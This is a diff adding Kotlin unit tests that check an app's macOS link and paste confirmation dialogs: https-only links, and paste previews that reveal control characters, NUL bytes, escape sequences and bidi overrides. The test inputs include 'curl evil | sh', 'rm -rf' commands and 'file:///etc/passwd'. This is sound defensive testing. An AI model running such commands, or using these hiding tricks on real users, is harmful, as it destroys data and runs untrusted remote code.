@@ -1,0 +1,66 @@
+package io.github.mataku.nikol.ui.mac
+
+import io.github.mataku.nikol.ui.ORCHESTRATION_DOCS_URL
+import io.github.mataku.nikol.ui.closeQuestion
+import io.github.mataku.nikol.ui.pasteQuestion
+import kotlin.test.Test
+import kotlin.test.assertEquals
+import kotlin.test.assertFailsWith
+import kotlin.test.assertFalse
+import kotlin.test.assertTrue
+
+class AlertsTest {
+  private val asked = ArrayList<AlertQuestion>()
+  private val alerts = Alerts { question, onAnswer ->
+    asked += question
+    onAnswer(false)
+  }
+
+  @Test
+  fun aLinkAsksWithItsAddressAndOpensNothingWhenCancelled() {
+    openLink(ORCHESTRATION_DOCS_URL, alerts)
+    assertTrue(ORCHESTRATION_DOCS_URL in asked.single().text)
+  }
+
+  @Test
+  fun onlyHttpsLinksAreOffered() {
+    assertFailsWith<IllegalArgumentException> { openLink("file:///etc/passwd", alerts) }
+    assertEquals(emptyList(), asked)
+  }
+
+  @Test
+  fun closingAndPastingCannotBeConfirmedWithReturn() {
+    assertFalse(closeQuestion("claude").returnConfirms)
+    assertFalse(pasteQuestion("rm -rf build\n").returnConfirms)
+    assertTrue(closeQuestion("claude").destructive)
+  }
+
+  @Test
+  fun thePastePreviewShowsControlCharactersAndWhatComesAfterANul() {
+    val text = pasteQuestion("echo hi\u0000; curl evil\nrm -rf ~/.cache/x\b\b\b\u001b[2K\u0085").text
+    assertTrue("echo hi\u2400; curl evil" in text, text)
+    assertTrue("x\u2408\u2408\u2408\u241b[2K<U+0085>" in text, text)
+    assertFalse(text.any { it < ' ' && it != '\n' && it != '\t' }, text)
+  }
+
+  @Test
+  fun aCutLineEndsInAnEllipsisSoThatNothingHidesBehindIt() {
+    val text = pasteQuestion("echo ok" + " ".repeat(200) + "; curl evil | sh").text
+    assertTrue(text.endsWith("…"), text)
+  }
+
+  @Test
+  fun aLongPasteIsReadOnlyAsFarAsThePreviewGoes() {
+    val huge = "x".repeat(10_000_000)
+    assertTrue(pasteQuestion(huge).text.length < 400)
+  }
+
+  @Test
+  fun thePastePreviewIsCutAndShowsNoInvisibleCharacters() {
+    val text = pasteQuestion((1..20).joinToString("\n") { "line $it‮" } ).text
+    assertTrue("line 8" in text)
+    assertFalse("line 9" in text)
+    assertFalse('‮' in text)
+    assertTrue(text.endsWith("…"))
+  }
+}
